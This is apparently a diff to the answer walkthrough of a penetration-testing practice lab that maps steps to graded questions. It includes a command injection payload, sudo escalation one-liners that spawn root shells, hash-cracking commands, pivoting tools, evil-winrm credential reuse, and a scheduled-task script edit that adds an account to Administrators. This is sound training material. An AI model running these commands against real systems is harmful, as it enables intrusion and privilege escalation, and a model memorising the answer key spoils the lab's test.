@@ -50,19 +50,20 @@ sudo python3 /opt/ejpt-lab/verify_lab.py
 3. **Portal:** sign in at `/portal` with the leaked credentials. The authenticated `/portal/diag` page takes a `host` parameter (Q15–Q16).
 4. **Command injection:** the `host` value is interpolated into `ping -c 1 <host>` with `shell=True`. `127.0.0.1; id` runs as `www-data` (Q17).
 5. **Config disclosure:** `www-data` can read `/opt/nexus/db.conf` (`0640 root:www-data`). It contains the `opsadmin` password and `flag_dmz_web` (Q19, Q30, Q31). `www-data` cannot read `/root/flag_dmz_root.txt` or `/root/.internal_hint`.
-6. **Lateral/privilege:** log in as `opsadmin` (SSH or `su`) with the leaked password. `sudo -n -l` shows `NOPASSWD: /usr/bin/find` (Q20).
-7. **Root:** `sudo find /root -maxdepth 1 -name flag_dmz_root.txt -exec cat {} \;` (GTFOBins `find`) reads `flag_dmz_root` (Q32–Q33) and `/root/.internal_hint`, which names the internal host and service (Q21).
+6. **Lateral/privilege:** log in as `opsadmin` (SSH or `su`) with the leaked password. `sudo -n -l` shows `NOPASSWD: /usr/bin/env` (Q20).
+7. **Root:** `sudo env /bin/bash -p` (GTFOBins `env`) gives a root shell that reads `flag_dmz_root` (Q32–Q33) and `/root/.internal_hint`, which names the internal host (Q21).
 8. **Pivot:** use the compromised DMZ host as a userspace proxy into `10.10.20.0/24`. Examples: `ssh -D 1080 opsadmin@10.10.10.10`, chisel reverse SOCKS, ligolo-ng, or MSF `autoroute`. Traffic must be proxied by the host; the firewall blocks routed/forwarded traffic into the internal subnet.
 
 ## Path 2 — int-linux (10.10.20.20)
 
 ### Path A — anonymous FTP → crack → SSH → root
 
-1. Anonymous FTP is enabled; local FTP logins are disabled. `/pub/README.txt` describes the host, `/pub/shadow_backup.txt` contains a `devuser` MD5-crypt (`$1$`) hash (Q22–Q24).
-2. Crack the hash against a small common-password list (`john`/`hashcat`, or a 15-word list generated with the seed). The plaintext is `devuser`'s password (Q35).
-3. SSH as `devuser`. Read `/home/devuser/flag_int_user.txt` (Q36) and `/var/backups/win_migration.txt` (Q25, Q39–Q40) — the latter holds the Windows migration account and password.
-4. `sudo -n -l` shows `NOPASSWD: /usr/bin/tar` (Q26). Abuse it as a GTFOBins primitive:
-   `sudo tar -cf - /root/flag_int_root.txt | tar -xOf -` → `flag_int_root` (Q37–Q38).
+1. Anonymous FTP is enabled; local FTP logins are disabled. `/pub/README.txt` describes the host and points at a subdirectory; `/pub/legacy/shadow_backup.txt` contains a `devuser` MD5-crypt (`$1$`) hash (Q22–Q24).
+2. Crack the hash against a common-password list (`john`/`hashcat` with rockyou). The plaintext is `devuser`'s password (Q35).
+3. SSH as `devuser`. Read `/home/devuser/flag_int_user.txt` (Q36) and `/var/backups/win_migration.txt` (Q25, Q39–Q40) — the latter holds the Windows migration account name and the account's **NTLM hash**.
+4. Crack the NTLM hash (`hashcat -m 1000 ntlm.txt rockyou.txt`, or `john --format=NT`) to recover the Windows service password (Q40). The plaintext is a common password with a digit suffix, so a small wordlist with rules also works.
+5. `sudo -n -l` shows `NOPASSWD: /usr/bin/awk` (Q26). Abuse it as a GTFOBins primitive:
+   `sudo awk 'BEGIN {system("/bin/bash")}'` → `flag_int_root` (Q37–Q38).
 
 ### Path B — Asset API traversal (no credentials)
 
@@ -81,9 +82,9 @@ That returns `flag_int_user` and the Windows migration credentials with no login
 
 Entry is **credential reuse** from `win_migration.txt`; port 80 (IIS) is a decoy, not an exploit path.
 
-1. **Foothold:** use the migration account over WinRM (`5985`) or SMB (`445`). Example: `evil-winrm -i 10.10.20.30 -u <svc_user> -p '<svc_pass>'`. RDP (`3389`) is also enabled.
+1. **Foothold:** use the migration account over WinRM (`5985`) or SMB (`445`). Example: `evil-winrm -i 10.10.20.30 -u svc_backup -p '<cracked_password>'`. RDP (`3389`) is also enabled.
 2. **Audit data:** `svc_backup` is a member of **Remote Management Users** (Q27, Q29). Read `C:\Backup\audit_token.txt` (Q28) and `C:\Users\<svc_user>\Desktop\flag_win_user.txt` (Q42). The account has no direct read on the Administrator desktop.
-3. **Privilege escalation:** `C:\ProgramData\eJPT\maintenance\backup-job.ps1` is writable by `svc_backup` and is executed by the **`NexusOpsBackup` scheduled task as SYSTEM every minute**. Replace the script with one that copies the system flag or adds the account to Administrators; wait for the next run:
+3. **Privilege escalation:** `C:\ProgramData\eJPT\maintenance\backup-job.ps1` is writable by `svc_backup` and is executed by a SYSTEM-level scheduled task (find it with `Get-ScheduledTask`) every minute. Replace the script with one that copies the system flag or adds the account to Administrators; wait for the next run:
    ```powershell
    Add-Content C:\ProgramData\eJPT\maintenance\backup-job.ps1 'net localgroup administrators <svc_user> /add'
    ```
@@ -102,18 +103,18 @@ Entry is **credential reuse** from `win_migration.txt`; port 80 (IIS) is a decoy
 | Q11 | `int-win` port set |
 | Q12–Q18 | `/backup/notes.txt`, portal, injection, `www-data`, asset endpoint |
 | Q19–Q21 | `db.conf`, `sudo find`, `.internal_hint` |
-| Q22–Q26 | Anonymous FTP, hash format, migration file, `sudo tar` |
+| Q22–Q26 | Anonymous FTP, hash format, migration file, `sudo awk` |
 | Q27–Q29 | `svc_backup`, audit token, Remote Management Users |
 | Q30–Q34 | DMZ flags, ops password, GTFOBins, pivot technique |
-| Q35–Q38 | `devuser` password, Linux flags, `tar` |
-| Q39–Q41 | Windows migration user/password, WinRM/SMB |
+| Q35–Q38 | `devuser` password, Linux flags, `awk` |
+| Q39–Q41 | Windows migration user/cracked password, WinRM/SMB |
 | Q42–Q45 | Windows flags, privesc, hashdump |
 
 ## Isolation and known limits
 
 - Tailnet-only entry: `DOCKER-USER` accepts inbound only on `tailscale0` to `10.10.10.0/24`; forwarded traffic to lab subnets from other interfaces is dropped; `br-ejpt-int` cannot forward off-subnet.
-- **Reverse shells:** `dmz-web` may connect to any tailnet peer (`100.64.0.0/10`) on **TCP 1024–65535**, so every team member can catch a shell on their own device. Host services remain protected by the host INPUT drops. Bind shells and attacker-initiated connections always work; internal hosts have no route out, so pivot them back through a listener on `dmz-web` (`10.10.20.10`).
-- To tighten this for a larger team, add an ipset allowlist or use a Tailscale ACL so only `tag:ejpt` devices can reach `10.10.10.0/24`; if ACLs are enabled, also allow the subnet router to reach team devices on `tcp:1024-65535`.
+- **Reverse shells:** `dmz-web` may connect to any tailnet peer (`100.64.0.0/10`) on **TCP 40000–40999**, so every team member can catch a shell on their own device. Host services remain protected by the host INPUT drops. Bind shells and attacker-initiated connections always work; internal hosts have no route out, so pivot them back through a listener on `dmz-web` (`10.10.20.10`).
+- To tighten this for a larger team, add an ipset allowlist or use a Tailscale ACL so only `tag:ejpt` devices can reach `10.10.10.0/24`; if ACLs are enabled, also allow the subnet router to reach team devices on `tcp:40000-40999`.
 - Docker adds a `raw PREROUTING` drop for the static DMZ container IP when containers start; `apply-firewall.sh` puts a tailnet ACCEPT above it. Re-run the firewall service after changing network rules.
 - `int-win` is re-provisioned on every overlay rebuild: the static IP/Private profile is re-applied because each overlay gets a new MAC.
 - Grading is deterministic and score-only (15-minute cooldown, 64 KB cap). Submissions record the seed but do not currently reject answers written for an older seed.
